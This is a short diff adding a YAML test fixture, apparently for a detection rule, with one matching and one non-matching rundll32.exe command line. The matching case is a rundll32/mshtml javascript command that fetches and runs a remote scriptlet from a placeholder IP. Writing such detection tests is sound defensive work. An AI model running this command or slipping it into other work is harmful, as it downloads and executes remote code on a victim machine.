@@ -1,0 +1,6 @@
+match:
+  - Image: 'C:\Windows\System32\rundll32.exe'
+    CommandLine: 'rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();GetObject("script:http://198.51.100.9/x.sct")'
+nomatch:
+  - Image: 'C:\Windows\System32\rundll32.exe'
+    CommandLine: 'rundll32.exe shell32.dll,Control_RunDLL desk.cpl'
